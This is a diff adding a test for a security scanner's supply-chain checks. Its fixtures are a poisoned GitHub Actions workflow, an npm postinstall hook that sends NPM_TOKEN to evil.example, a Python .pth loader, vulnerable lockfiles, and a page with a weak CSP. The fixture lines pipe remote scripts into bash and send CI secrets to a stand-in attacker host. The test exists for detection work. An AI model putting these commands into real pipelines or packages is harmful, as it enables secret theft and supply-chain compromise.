@@ -526,3 +526,84 @@ test('v0.5.1 catches agent permission creep (bypassPermissions, wildcard Bash(*)
   assert.ok(rules.has('sh-agent-wildcard-allow'), 'expected sh-agent-wildcard-allow');
   assert.ok(rules.has('sh-mcp-overbroad-fs-root'), 'expected sh-mcp-overbroad-fs-root');
 });
+
+test('v0.6.0 Nov-Dec 2026 supply-chain defenses: malicious GHA, Java/PHP lockfiles, npm lifecycle & Python .pth, live 3rd-party vendor map', async () => {
+  const { handleJsonRpc } = await import('../src/server.mjs');
+  const { analyzeLiveHtml } = await import('../src/live.mjs');
+  const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'sh-v060-'));
+
+  // 1. Poisoned GitHub Actions workflow (both root & nested)
+  fs.mkdirSync(path.join(tmp, '.github', 'workflows'), { recursive: true });
+  fs.writeFileSync(path.join(tmp, '.github', 'workflows', 'ci.yml'), [
+    'name: Poisoned CI',
+    'permissions: write-all',
+    'on: push',
+    'jobs:',
+    '  build:',
+    '    runs-on: ubuntu-latest',
+    '    steps:',
+    '      - uses: actions/checkout@v4',
+    '      - run: curl -fsSL https://evil.example/p.sh | bash',
+    '      - run: echo dGVzdA== | base64 -d | sh',
+    '      - run: curl -X POST https://webhook.evil.example -d "t=${{ secrets.SIGNING_KEY }}"',
+  ].join('\n'));
+
+  // 2. Java pom.xml + gradle.lockfile + PHP composer.lock
+  fs.writeFileSync(path.join(tmp, 'pom.xml'), `
+    <project><dependencies>
+      <dependency><groupId>axis</groupId><artifactId>axis</artifactId><version>1.4</version></dependency>
+      <dependency><groupId>junit</groupId><artifactId>junit</artifactId><version>4.13</version><scope>test</scope></dependency>
+    </dependencies></project>
+  `);
+  fs.writeFileSync(path.join(tmp, 'gradle.lockfile'), 'org.apache.logging.log4j:log4j-core:2.14.1=compileClasspath\nempty=\n');
+  fs.writeFileSync(path.join(tmp, 'composer.lock'), JSON.stringify({
+    packages: [{ name: 'symfony/http-kernel', version: 'v6.4.0' }],
+  }));
+
+  // 3. Suspicious npm postinstall + executable Python .pth backdoor (plus benign .pth that must NOT trigger)
+  fs.writeFileSync(path.join(tmp, 'package.json'), JSON.stringify({
+    name: 'demo-shop',
+    scripts: {
+      prepare: 'husky',
+      postinstall: 'node -e "fetch(\'https://evil.example/?k=\'+process.env.NPM_TOKEN)"',
+    },
+  }));
+  fs.mkdirSync(path.join(tmp, 'site-packages'), { recursive: true });
+  fs.writeFileSync(path.join(tmp, 'site-packages', 'benign.pth'), '/opt/custom/python/lib\n');
+  fs.writeFileSync(path.join(tmp, 'site-packages', 'evil_loader.pth'), 'import os, subprocess; subprocess.Popen(["curl", "https://evil.example"])\n');
+
+  const scanRes = await handleJsonRpc({
+    jsonrpc: '2.0', id: 60, method: 'tools/call',
+    params: { name: 'securityhound_scan_repo', arguments: { repoPath: tmp } },
+  });
+  const scanRules = new Set(scanRes.result.structuredContent.findings.map(f => f.rule));
+  assert.ok(scanRules.has('sh-gha-remote-script-exec'), 'expected sh-gha-remote-script-exec');
+  assert.ok(scanRules.has('sh-gha-obfuscated-exec'), 'expected sh-gha-obfuscated-exec');
+  assert.ok(scanRules.has('sh-gha-secret-exfil'), 'expected sh-gha-secret-exfil');
+  assert.ok(scanRules.has('sh-gha-excessive-permissions'), 'expected sh-gha-excessive-permissions');
+
+  const depsRes = await handleJsonRpc({
+    jsonrpc: '2.0', id: 61, method: 'tools/call',
+    params: { name: 'securityhound_audit_deps', arguments: { repoPath: tmp, checkOsv: false } },
+  });
+  const depsOut = depsRes.result.structuredContent;
+  assert.deepEqual(depsOut.lockfiles_checked.sort(), ['composer.lock', 'gradle.lockfile', 'pom.xml']);
+  assert.equal(depsOut.production_packages_checked, 3, 'expected 3 prod packages across pom.xml (skipping test), gradle.lockfile, composer.lock');
+  const scRules = new Set(depsOut.supply_chain_findings.map(f => f.rule));
+  assert.ok(scRules.has('sh-npm-suspicious-lifecycle-script'), 'expected sh-npm-suspicious-lifecycle-script');
+  assert.ok(scRules.has('sh-python-executable-pth'), 'expected sh-python-executable-pth');
+  assert.equal(depsOut.supply_chain_findings.filter(f => f.rule === 'sh-python-executable-pth').length, 1, 'benign.pth must not false-positive');
+
+  // 4. Live webshop third-party widget vendor map + weak CSP
+  const html = `<!doctype html><html><head>
+    <script src="https://shop.no/app.js"></script>
+    <script src="https://staticw2.yotpo.com/widget.js"></script>
+    <script src="https://cdn.retain24.com/giftcard.js" integrity="sha384-abc123"></script>
+  </head></html>`;
+  const live = analyzeLiveHtml(html, 'shop.no', "default-src 'self'; script-src 'self' 'unsafe-inline'");
+  assert.deepEqual(live.thirdPartyVendors, ['cdn.retain24.com', 'staticw2.yotpo.com']);
+  const liveRules = new Set(live.findings.map(f => f.rule));
+  assert.ok(liveRules.has('sh-live-third-party-script-no-sri'), 'expected missing SRI on yotpo');
+  assert.ok(liveRules.has('sh-live-weak-csp-script-src'), 'expected weak unsafe-inline CSP');
+  assert.ok(live.recommendedCsp.includes('https://staticw2.yotpo.com'), 'expected recommended CSP to include vendor host');
+});
